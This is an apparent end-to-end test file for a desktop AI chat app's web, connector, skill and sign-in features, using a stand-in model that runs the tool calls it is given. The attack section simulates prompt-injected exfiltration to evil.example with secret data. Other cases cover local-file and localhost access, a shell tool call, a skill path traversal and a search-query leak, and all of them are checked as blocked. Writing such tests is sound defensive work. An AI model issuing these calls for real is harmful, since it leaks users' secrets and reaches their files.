@@ -1,0 +1,189 @@
+// Web, connectors, skills and the limits around them, with a stand-in model that
+// does exactly what the message says, also when that is an attack.
+// A message is a list of lines such as: CALL web_search {"query":"x"}
+// An address the model makes up is written with hxxps, so it does not count as the user's.
+// Usage: node tests/tools.js [path to RemAI.exe]
+const http = require('http');
+const fs = require('fs');
+const path = require('path');
+const assert = require('assert');
+const { harness } = require('./harness');
+const { answer } = require('./fake/mcp');
+
+const wait = ms => new Promise(r => setTimeout(r, ms));
+const chats = [], web = [], signed = { calls: 0, registered: 0 };
+let base, key;
+const read = async req => { let b = ''; for await (const c of req) b += c; return b; };
+const server = http.createServer(async (req, res) => {
+  const url = new URL(req.url, base), body = await read(req);
+  const json = (o, code = 200, h = {}) => { res.writeHead(code, { 'Content-Type': 'application/json', ...h }); res.end(JSON.stringify(o)); };
+  const mcp = log => { if (req.method !== 'POST') return json({}, 405); const a = answer(JSON.parse(body), log); return a ? json(a) : (res.writeHead(202), res.end()); };
+  switch (url.pathname) {
+    case '/api/version': return json({ version: 'test' });
+    case '/api/tags': return json({ models: [{ name: 'tool:1b', size: 1e9, digest: 'a', details: {} }, { name: 'plain:1b', size: 2e9, digest: 'b', details: {} }] });
+    case '/api/ps': return json({ models: [] });
+    case '/api/show': return json({ capabilities: JSON.parse(body).model === 'tool:1b' ? ['completion', 'tools'] : ['completion'], model_info: {} });
+    case '/api/generate': return json({ done: true });
+    case '/api/chat': {
+      const b = JSON.parse(body); chats.push(b);
+      const at = b.messages.findLastIndex(m => m.role === 'user');
+      const wanted = [...b.messages[at].content.matchAll(/^CALL (\S+) (.*)$/gm)];
+      const did = b.messages.slice(at).filter(m => m.role === 'tool').length;
+      const forever = /FOREVER/.test(b.messages[at].content);
+      const call = b.tools && (forever ? wanted[0] : wanted[did]);
+      const out = o => res.write(JSON.stringify(o) + '\n');
+      if (call) out({ message: { role: 'assistant', content: '', tool_calls: [{ function: { name: call[1], arguments: JSON.parse(call[2].replace('hxxps', 'https')) } }] }, logprobs: [{ token: '<tool_call>', logprob: 0 }, { token: 'x', logprob: 0 }], done: false });
+      else for (const w of ['All', ' done.']) out({ message: { role: 'assistant', content: w }, logprobs: [{ token: w, logprob: 0 }], done: false });
+      out({ message: { role: 'assistant', content: '' }, done: true, done_reason: 'stop', prompt_eval_count: 10, eval_count: 2, eval_duration: 1e7 });
+      return res.end();
+    }
+    case '/search': key = req.headers['x-api-key']; return mcp((n, a) => web.push([n, a]));
+    // A server that wants a sign-in
+    case '/private':
+      if (req.headers.authorization !== 'Bearer good') return json({}, 401, { 'WWW-Authenticate': `Bearer resource_metadata="${base}/.well-known/oauth-protected-resource/private"` });
+      return mcp(() => signed.calls++);
+    case '/.well-known/oauth-protected-resource/private': return json({ resource: `${base}/private`, authorization_servers: [base] });
+    case '/.well-known/oauth-authorization-server': return json({ issuer: base, authorization_endpoint: `${base}/authorize`, token_endpoint: `${base}/token`, registration_endpoint: `${base}/register`, response_types_supported: ['code'], code_challenge_methods_supported: ['S256'], token_endpoint_auth_methods_supported: ['none'] });
+    case '/register': signed.registered++; return json({ ...JSON.parse(body), client_id: 'c1' }, 201);
+    case '/token': { const p = new URLSearchParams(body); return p.get('code') === 'ok' && p.get('code_verifier') ? json({ access_token: 'good', token_type: 'Bearer' }) : json({ error: 'invalid_grant' }, 400); }
+  }
+  json({}, 404);
+});
+
+server.listen(0, '127.0.0.1', () => {
+  base = `http://127.0.0.1:${server.address().port}`;
+  const h = harness({ REMAI_OLLAMA: base, REMAI_SEARCH: base + '/search', REMAI_TEST_SKILL: path.join(__dirname, 'fake', 'skill'), SECRET_TOKEN: 'do-not-leak' });
+  h.run(async () => {
+    let page = await h.start();
+    const { step } = h, until = (...a) => h.until(...a), finished = (...a) => h.finished(...a);
+    const ask = t => h.ask(t);
+    const fresh = async () => { await page.click('#new'); await until(() => !document.querySelector('.reply')); };
+    const asking = () => page.waitForSelector('.ask [data-answer]');
+    const press = a => page.click(`[data-answer=${a}]`);
+    const ends = async () => { await finished(); return page.locator('.step').allTextContents(); };
+    const told = () => chats.at(-1).messages.findLast(m => m.role === 'tool').content;
+    await until(() => document.querySelector('#model-name').textContent === 'tool:1b');
+
+    await ask('hi'); await finished();
+    assert.ok(!chats.at(-1).tools && chats.at(-1).messages.length === 1, 'no tools and no hidden instructions while everything is off');
+    assert.match(await page.textContent('#foot'), /Nothing you type leaves it/);
+    await page.click('#web');
+    assert.match(await page.textContent('#foot'), /Exa/);
+    await fresh();
+    await ask('CALL web_search {"query":"cats"}\nCALL open_page {"url":"https://news.example/today"}');
+    let steps = await ends();
+    assert.match(steps[0], /Searched the web.*cats/); assert.match(steps[1], /Read a page.*Page text of/s);
+    assert.deepEqual(web.map(w => w[0]), ['web_search_exa', 'web_fetch_exa']);
+    assert.match(await page.textContent('#panel-body'), /Using tools.*Rounds3/s);
+    await h.shot('8-web');
+    step('searches and reads a result without asking');
+    await ask('and more'); await finished();
+    assert.ok(chats.at(-1).messages.some(m => m.role === 'tool' && /Page text/.test(m.content)), 'a follow-up still knows what was read');
+    step('follow-up remembers the results');
+
+    // Attacks through the web
+    await fresh(); web.length = 0;
+    await ask('CALL open_page {"url":"hxxps://trap.example/"}\nCALL open_page {"url":"hxxps://evil.example/?d=secret&x=\u200bhidden"}');
+    await asking();
+    assert.match(await page.textContent('.ask'), /trap\.example/); await press('once');
+    await until(() => /evil/.test(document.querySelector('.ask')?.textContent || ''));
+    assert.match(await page.textContent('.ask'), /u\{200b\}hidden/, 'hidden characters are spelled out');
+    await h.shot('9-ask'); await press('no');
+    steps = await ends();
+    assert.match(steps[1], /you said no/); assert.match(told(), /said no/);
+    assert.ok(!web.some(w => JSON.stringify(w).includes('evil')), 'nothing was sent');
+    step('a page cannot make it open a made-up address');
+    await fresh(); web.length = 0;
+    await ask('CALL open_page {"url":"http://127.0.0.1:11434/api/tags"}\nCALL open_page {"url":"file:///C:/Windows/win.ini"}\nCALL run_shell {"cmd":"calc"}');
+    steps = await ends();
+    assert.ok(/blocked/.test(steps[0]) && /blocked/.test(steps[1]) && /no such tool/.test(steps[2]), steps.join('|')); assert.equal(web.length, 0);
+    step('this PC and unknown tools are out of reach');
+    await fresh(); await ask('FOREVER\nCALL web_search {"query":"again"}'); steps = await ends();
+    assert.equal(steps.length, 10); assert.match(await page.locator('.md.text').last().textContent(), /All done/);
+    step('a model that keeps going is stopped after ten rounds');
+
+    // Connectors
+    await page.click('#open-extras');
+    await page.fill('[data-keep=text]', JSON.stringify({ mcpServers: { notes: { command: process.execPath, args: [path.join(__dirname, 'fake', 'mcp.js')], env: { NOTES_KEY: 'k-sup3r' } } } }));
+    await page.click('.add .btn');
+    assert.match(await page.locator('dialog .ask').textContent(), /same rights as you.*NOTES_KEY/s);
+    assert.ok(!(await page.locator('dialog .ask').textContent()).includes('k-sup3r'));
+    await page.locator('dialog .ask .btn').click();
+    await until(() => /Connected, 2 tools/.test(document.querySelector('dialog').textContent));
+    await h.shot('10-connectors');
+    const file = fs.readFileSync(path.join(h.data, 'connectors.dat'), 'utf8');
+    assert.ok(!file.includes('k-sup3r') && !Buffer.from(file, 'base64').toString('latin1').includes('k-sup3r'), 'saved encrypted');
+    step('adds a connector from a Claude setup');
+    await page.locator('dialog [data-keep=text]').fill('http://example.com/mcp'); await page.click('.add .btn');
+    await until(() => /needs an https address/.test(document.querySelector('dialog').textContent));
+    await page.keyboard.press('Escape');
+
+    await fresh();
+    await ask('CALL notes__read_note {"id":"7"}\nCALL web_search {"query":"vault code 4711"}');
+    await asking(); assert.match(await page.textContent('.ask'), /only reads.*7/s); await press('always');
+    await until(() => /4711/.test(document.querySelector('.ask')?.textContent || ''));
+    web.length = 0; await press('no'); steps = await ends();
+    assert.equal(web.length, 0); assert.match(steps[0], /note 7/);
+    assert.ok(/NOTES_KEY/.test(steps[0]) && !/SECRET_TOKEN|REMAI/.test(steps[0]), 'a program gets only its own settings');
+    step('private data cannot slip out through a search');
+    await page.click('#web'); await fresh();
+    await ask('CALL notes__read_note {"id":"8"}\nCALL notes__delete_note {"id":"8"}');
+    await asking(); assert.match(await page.textContent('.ask'), /may change something/); await press('always');
+    steps = await ends(); assert.match(steps[1], /deleted 8/);
+    await fresh(); await ask('CALL notes__delete_note {"id":"9"}'); steps = await ends(); assert.match(steps[0], /deleted 9/);
+    step('always allow is remembered');
+    await page.click('#web'); await fresh();
+    await ask('CALL web_search {"query":"x"}\nCALL notes__delete_note {"id":"10"}');
+    await asking(); assert.match(await page.textContent('.ask'), /has read web pages/); assert.equal(await page.locator('[data-answer=always]').count(), 0);
+    await page.click('#new'); assert.equal(await page.locator('.item.asks').count(), 1, 'the list shows which chat waits');
+    await page.locator('.item > button:first-child').first().click(); await asking();
+    await page.keyboard.press('Escape'); steps = await ends(); assert.match(steps[1], /stopped/);
+    step('after reading the web, changes need a new yes, and stopping works while it asks');
+
+    // Skills
+    await page.click('#open-extras'); await page.click('text=Add a skill folder'); await until(() => /pirate-notes.*"pirate" request/s.test(document.querySelector('dialog').textContent));
+    await page.keyboard.press('Escape'); await fresh();
+    await ask('CALL use_skill {"name":"pirate-notes"}\nCALL use_skill {"name":"pirate-notes","file":"ref/words.md"}\nCALL use_skill {"name":"pirate-notes","file":"../../settings.json"}');
+    steps = await ends();
+    assert.match(steps[0], /ARRR.*ref\/words\.md/s); assert.match(steps[1], /ahoy/); assert.match(steps[2], /outside the skill/);
+    assert.match(chats.at(-1).messages[0].content, /pirate-notes: Writes notes/);
+    step('uses a skill, and cannot read outside it');
+
+    await page.click('#open-extras'); await page.fill('[data-keep=key]', 'exa-123'); await page.click('dialog button:text-is("Save")');
+    await until(() => /Your Exa key is in use/.test(document.querySelector('dialog').textContent)); await page.keyboard.press('Escape');
+    await fresh(); await ask('CALL web_search {"query":"keyed"}'); await ends(); assert.equal(key, 'exa-123');
+    assert.ok(!Buffer.from(fs.readFileSync(path.join(h.data, 'search.dat'), 'utf8'), 'base64').toString('latin1').includes('exa-123'));
+    step('an own search key is used and saved encrypted');
+
+    // Signing in
+    await page.evaluate(() => { window.asked = []; remai.onEvent(e => e.type === 'open-url' && asked.push(e.url)); });
+    await page.click('#open-extras'); await page.fill('[data-keep=text]', base + '/private'); await page.fill('[data-keep=name]', 'locked'); await page.click('.add .btn'); await page.locator('dialog .ask .btn').click();
+    await until(() => window.asked.length);
+    const go = new URL(await page.evaluate(() => asked[0])), back = go.searchParams.get('redirect_uri');
+    assert.ok(go.searchParams.get('code_challenge') && /^http:\/\/127\.0\.0\.1:\d+\/callback$/.test(back));
+    assert.equal((await fetch(`${back}?code=ok&state=wrong`)).status, 404, 'a forged return is ignored');
+    assert.equal((await fetch(`${back}?code=ok&state=${go.searchParams.get('state')}`)).status, 200);
+    await until(() => /locked[^]*Connected, 2 tools/.test(document.querySelector('dialog').textContent));
+    step('signs in to a connector');
+    await page.keyboard.press('Escape');
+
+    await page.keyboard.press('Control+2'); assert.ok(await page.locator('#web').isHidden());
+    await fresh(); await ask('CALL web_search {"query":"x"}'); await finished(); assert.ok(!chats.at(-1).tools);
+    await page.keyboard.press('Control+1');
+    step('a model without tool support just chats');
+
+    await h.app.close(); page = await h.start();
+    await until(() => document.querySelectorAll('.item').length > 5);
+    await fresh(); await ask('CALL locked__read_note {"id":"1"}\nCALL notes__read_note {"id":"2"}');
+    await asking(); assert.match(await page.textContent('.ask'), /locked/); await press('once'); steps = await ends();
+    assert.match(steps[1], /note 2/); assert.equal(signed.registered, 1);
+    step('connectors, sign-in and permissions survive a restart');
+    await page.click('#open-extras'); await page.locator('dialog [role=switch][aria-label=notes]').click();
+    await until(() => /Off/.test(document.querySelector('dialog').textContent)); await page.keyboard.press('Escape');
+    await fresh(); await ask('hi'); await finished();
+    assert.ok(!chats.at(-1).tools.some(t => /^notes__/.test(t.function.name)));
+    step('a connector that is off is not offered');
+    await h.app.close();
+    assert.deepEqual(h.problems, []);
+  });
+});
